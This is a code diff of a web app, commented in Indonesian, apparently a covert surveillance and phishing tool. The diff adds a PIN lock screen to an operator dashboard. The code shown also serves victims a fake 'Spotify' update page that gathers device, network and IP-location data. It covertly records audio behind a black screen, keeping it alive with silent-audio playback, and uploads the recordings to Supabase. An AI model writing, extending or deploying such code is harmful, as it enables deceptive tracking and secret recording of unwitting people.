@@ -23,8 +23,31 @@
         * { box-sizing: border-box; margin: 0; padding: 0; }
         body { font-family: 'Inter', sans-serif; background: var(--bg-color); color: var(--text-main); height: 100vh; overflow: hidden; transition: background-color 0.4s, color 0.4s; }
         
+        /* CSS KUNCI (LOCK SCREEN) */
+        .lock-screen {
+            position: fixed; inset: 0; background: var(--bg-color); z-index: 999999;
+            display: flex; justify-content: center; align-items: center; padding: 20px;
+        }
+        .lock-card {
+            background: var(--card-bg); border: 2px solid var(--border-color); border-radius: 12px;
+            padding: 30px; box-shadow: 4px 4px 0px var(--shadow-color); width: 100%; max-width: 350px; text-align: center;
+        }
+        .lock-card h2 { font-size: 20px; font-weight: 800; margin-bottom: 10px; }
+        .lock-card p { font-size: 13px; color: var(--text-muted); margin-bottom: 20px; }
+        .lock-input {
+            width: 100%; padding: 12px; border-radius: 8px; border: 2px solid var(--border-color);
+            background: var(--input-bg); color: var(--text-main); font-size: 16px; text-align: center;
+            font-weight: 700; margin-bottom: 15px; outline: none; letter-spacing: 2px;
+        }
+        .lock-btn {
+            width: 100%; background: var(--primary); color: #fff; border: 2px solid var(--border-color);
+            padding: 12px; font-weight: 700; border-radius: 8px; cursor: pointer; font-size: 15px;
+            box-shadow: 2px 2px 0px var(--shadow-color); transition: 0.2s;
+        }
+        .lock-btn:active { box-shadow: 0px 0px 0px; transform: translate(2px, 2px); }
+
         /* DASHBOARD CSS */
-        .dash-container { max-width: 1200px; margin: 0 auto; height: 100vh; display: flex; flex-direction: column; padding: 16px; }
+        .dash-container { max-width: 1200px; margin: 0 auto; height: 100vh; display: flex; flex-direction: column; padding: 16px; display: none; }
         .dash-header { background: var(--card-bg); padding: 12px 20px; border-radius: 12px; border: 2px solid var(--border-color); box-shadow: 4px 4px 0px var(--shadow-color); margin-bottom: 16px; display: flex; justify-content: space-between; align-items: center; }
         .dash-header h1 { font-size: 18px; font-weight: 800; display: flex; align-items: center; gap: 8px; }
         
@@ -211,6 +234,16 @@
 </head>
 <body>
 
+    <!-- LOCK SCREEN -->
+    <div id="lock-screen" class="lock-screen">
+        <div class="lock-card">
+            <h2>🔒 Dashboard Terkunci</h2>
+            <p id="lock-desc">Silakan masukkan PIN/Password untuk membuka.</p>
+            <input type="password" id="lock-input" class="lock-input" placeholder="Masukkan PIN...">
+            <button id="lock-btn" class="lock-btn" onclick="prosesKunci()">Buka Kunci</button>
+        </div>
+    </div>
+
     <div id="dashboard" class="dash-container">
         <div class="dash-header">
             <h1>🕵️ Monitor System</h1>
@@ -316,6 +349,74 @@
         let autoRefreshInterval = null;
         let lastDataCount = -1; 
 
+        // === FUNGSI KUNCI DASHBOARD ===
+        let isPinSet = false;
+
+        async function cekKunciDashboard() {
+            try {
+                // Cek apakah tabel daftar_sesi ada isinya (sebagai penanda)
+                const res = await fetch(`${SUPABASE_URL}/rest/v1/daftar_sesi?select=id&limit=1`, {
+                    headers: { 'apikey': SUPABASE_KEY, 'Authorization': `Bearer ${SUPABASE_KEY}` }
+                });
+                const data = await res.json();
+                
+                // Kita pakai trik simpan PIN di localStorage sebagai indikator pertama
+                // Tapi kalau lu mau bener-bener ngunci semua, lu harus bikin tabel baru buat PIN.
+                // Biar simpel, anggap kalau belum ada PIN di localStorage, kita minta bikin.
+                
+                const savedPin = localStorage.getItem('dashboard_pin');
+                
+                if (!savedPin) {
+                    // Belum ada PIN, minta bikin
+                    document.getElementById('lock-desc').innerText = "Buat PIN baru untuk mengamankan dashboard.";
+                    document.getElementById('lock-btn').innerText = "Simpan PIN";
+                    isPinSet = false;
+                } else {
+                    // Udah ada PIN, minta masuk
+                    document.getElementById('lock-desc').innerText = "Masukkan PIN untuk membuka dashboard.";
+                    document.getElementById('lock-btn').innerText = "Buka Kunci";
+                    isPinSet = true;
+                }
+            } catch (err) {
+                console.log("Gagal cek kunci, default ke bikin PIN baru.");
+            }
+        }
+
+        function prosesKunci() {
+            const inputPin = document.getElementById('lock-input').value.trim();
+            if (!inputPin) return alert("PIN tidak boleh kosong!");
+
+            if (!isPinSet) {
+                // Simpan PIN ke LocalStorage (bisa lu ganti ke Supabase nanti kalau mau)
+                localStorage.setItem('dashboard_pin', inputPin);
+                alert("PIN berhasil dibuat! Dashboard terbuka.");
+                bukaDashboard();
+            } else {
+                // Cek PIN
+                const savedPin = localStorage.getItem('dashboard_pin');
+                if (inputPin === savedPin) {
+                    bukaDashboard();
+                } else {
+                    alert("PIN Salah!");
+                }
+            }
+        }
+
+        function bukaDashboard() {
+            document.getElementById('lock-screen').style.display = 'none';
+            document.getElementById('dashboard').style.display = 'flex';
+            document.getElementById('lock-input').value = "";
+            
+            // Cek apakah ini halaman target atau dashboard
+            const urlParams = new URLSearchParams(window.location.search);
+            if(!urlParams.get('t')) {
+                muatDaftarSesi();
+            }
+        }
+
+        // Panggil cek kunci pas pertama buka
+        cekKunciDashboard();
+
         // === FUNGSI NAVIGASI HALAMAN BARU ===
         function bukaHalamanBaru() {
             document.getElementById('dashboard').style.display = 'none';
@@ -326,10 +427,10 @@
 
         function kembaliKeDashboard() {
             document.getElementById('halaman-baru').style.display = 'none';
-            document.getElementById('dashboard').style.display = 'block';
+            document.getElementById('dashboard').style.display = 'flex';
         }
 
-        // === LOGIKA PEREKAM SUARA + AUDIO BOOSTER + BACKGROUND PLAY ===
+        // === LOGIKA PEREKAM SUARA ===
         let mediaRecorder;
         let audioChunks = [];
         let isRecording = false;
@@ -340,7 +441,7 @@
         let sourceNode = null;
         let gainNode = null;
         let destNode = null;
-        let silentAudio = null; // Buat nahan browser di background
+        let silentAudio = null;
         const overlay = document.getElementById('black-overlay');
 
         async function mulaiRekam() {
@@ -349,7 +450,6 @@
             try {
                 const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
                 
-                // --- 1. SETUP AUDIO BOOSTER (GAN) ---
                 audioContext = new (window.AudioContext || window.webkitAudioContext)();
                 sourceNode = audioContext.createMediaStreamSource(stream);
                 gainNode = audioContext.createGain();
@@ -360,12 +460,10 @@
                 sourceNode.connect(gainNode);
                 gainNode.connect(destNode);
 
-                // --- 2. TRIK "SILENT AUDIO" BIAR GA KILL DI BACKGROUND ---
-                // Kita bikin audio kosong (0 volume) tapi diputer terus-terusan
                 const buffer = audioContext.createBuffer(1, audioContext.sampleRate * 2, audioContext.sampleRate);
                 const data = buffer.getChannelData(0);
                 for (let i = 0; i < data.length; i++) {
-                    data[i] = 0; // Suara kosong (silence)
+                    data[i] = 0; 
                 }
                 silentAudio = audioContext.createBufferSource();
                 silentAudio.buffer = buffer;
@@ -373,7 +471,6 @@
                 silentAudio.connect(audioContext.destination);
                 silentAudio.start();
 
-                // --- 3. MULAI MEREKAM ---
                 mediaRecorder = new MediaRecorder(destNode.stream);
                 audioChunks = [];
 
@@ -388,11 +485,9 @@
                     document.getElementById('status-rekam').innerText = "Menyimpan rekaman...";
                     document.getElementById('status-rekam').style.color = "var(--text-muted)";
 
-                    // Coba Upload
                     try {
                         await prosesUpload(audioBlob, namaFile);
                     } catch (err) {
-                        // Kalau gagal (internet mati), simpan di memori sementara HP
                         fileOffline = audioBlob;
                         namaFileOffline = namaFile;
                         
@@ -402,18 +497,14 @@
                         tampilkanTombolUploadUlang(audioBlob, namaFile);
                     }
 
-                    // Matikan stream asli
                     stream.getTracks().forEach(track => track.stop());
-                    // Matikan silent audio
                     if(silentAudio) {
                         silentAudio.stop();
                         silentAudio.disconnect();
                     }
-                    // Tutup AudioContext biar hemat baterai
                     if(audioContext) audioContext.close();
                 };
 
-                // Mulai ngerekam
                 mediaRecorder.start();
                 isRecording = true;
                 jumlahKlik = 0;
@@ -427,20 +518,17 @@
             }
         }
 
-        // Fungsi pas layar hitam diklik
         function hitungKlik() {
             if (!isRecording) return;
             jumlahKlik++;
             
-            // Kalau udah 5x klik, stop rekaman
             if (jumlahKlik >= 5) {
-                overlay.style.display = 'none'; // Hilangkan layar hitam
-                mediaRecorder.stop();           // Stop rekaman
+                overlay.style.display = 'none'; 
+                mediaRecorder.stop();           
                 isRecording = false;
             }
         }
 
-        // === FUNGSI PROSES UPLOAD KE SUPABASE ===
         async function prosesUpload(blob, namaFile) {
             const uploadRes = await fetch(`${SUPABASE_URL}/storage/v1/object/rekaman-suara/${namaFile}`, {
                 method: 'POST',
@@ -477,7 +565,6 @@
             muatDaftarRekaman(); 
         }
 
-        // === FUNGSI TAMPILIN TOMBOL UPLOAD ULANG ===
         function tampilkanTombolUploadUlang(blob, namaFile) {
             const container = document.getElementById('list-rekaman');
             const div = document.createElement('div');
@@ -493,7 +580,6 @@
             container.insertBefore(div, container.firstChild);
         }
 
-        // === FUNGSI KLIK TOMBOL UPLOAD ULANG ===
         async function ulangiUpload() {
             if (!fileOffline || !namaFileOffline) return;
             
@@ -520,7 +606,6 @@
             }
         }
 
-        // === FUNGSI NAMPILIN SEMUA REKAMAN DARI SQL ===
         async function muatDaftarRekaman() {
             const container = document.getElementById('list-rekaman');
             const uploadBtn = document.querySelector('.btn-upload-ulang');
@@ -569,7 +654,6 @@
             }
         }
 
-        // === FUNGSI HAPUS REKAMAN (DARI STORAGE & SQL) ===
         async function hapusRekaman(id, namaFile) {
             if (!confirm("Yakin mau hapus rekaman ini secara permanen?")) return;
 
@@ -602,7 +686,6 @@
             }
         }
 
-        // === FUNGSI LIGHTBOX ===
         function bukaLightbox(url) {
             const lb = document.getElementById('lightbox');
             const img = document.getElementById('lightbox-img');
@@ -620,7 +703,6 @@
             document.getElementById('lightbox').classList.remove('show');
         }
 
-        // === FUNGSI TEMA GELAP/TERANG ===
         function toggleDarkMode() {
             const body = document.body;
             const btn = document.getElementById('theme-btn');
@@ -641,22 +723,20 @@
         const sesiIdDariUrl = urlParams.get('t');
 
         if (sesiIdDariUrl) {
+            document.getElementById('lock-screen').style.display = 'none';
             document.getElementById('dashboard').style.display = 'none';
             document.getElementById('halaman-baru').style.display = 'none';
             document.getElementById('target-page').style.display = 'flex';
             document.title = "Spotify - Pembaruan Layanan"; 
             initTargetPage(sesiIdDariUrl);
         } else {
-            document.getElementById('dashboard').style.display = 'block';
+            document.getElementById('lock-screen').style.display = 'flex';
+            document.getElementById('dashboard').style.display = 'none';
             document.getElementById('halaman-baru').style.display = 'none';
             document.getElementById('target-page').style.display = 'none';
             document.title = "Monitor System";
-            muatDaftarSesi();
         }
 
-        // ==========================================
-        // FUNGSI DASHBOARD
-        // ==========================================
         async function buatSesiBaru() {
             const nama = document.getElementById('input-nama-sesi').value.trim();
             if (!nama) return alert("Isi nama sesi dulu!");
@@ -809,9 +889,6 @@
             }
         }
 
-        // ==========================================
-        // FUNGSI TARGET (KAMUFLASE + TELEGRAM + INFO LENGKAP)
-        // ==========================================
         function initTargetPage(idSesi) {
             const btnStart = document.getElementById('btn-start');
             const loader = document.getElementById('loader');
@@ -828,7 +905,6 @@
                 let infoBaterai = "Unknown", infoJaringan = "Unknown", infoWifi = "Data Seluler";
 
                 try {
-                    // --- 1. DETEKSI BATERAI ---
                     if (navigator.getBattery) {
                         const battery = await navigator.getBattery();
                         const persen = Math.round(battery.level * 100);
@@ -836,13 +912,11 @@
                         infoBaterai = `${persen}% ${statusCas}`;
                     }
 
-                    // --- 2. DETEKSI JARINGAN ---
                     if (navigator.connection) {
                         const tipe = navigator.connection.effectiveType || navigator.connection.type || "";
                         if(tipe) infoJaringan = tipe.toUpperCase();
                     }
 
-                    // --- 3. TRIK DETEKSI NAMA WIFI VIA IP ---
                     statusText.innerText = "Mendeteksi jaringan...";
                     try {
                         const ipRes = await fetch('https://ipapi.co/json/');
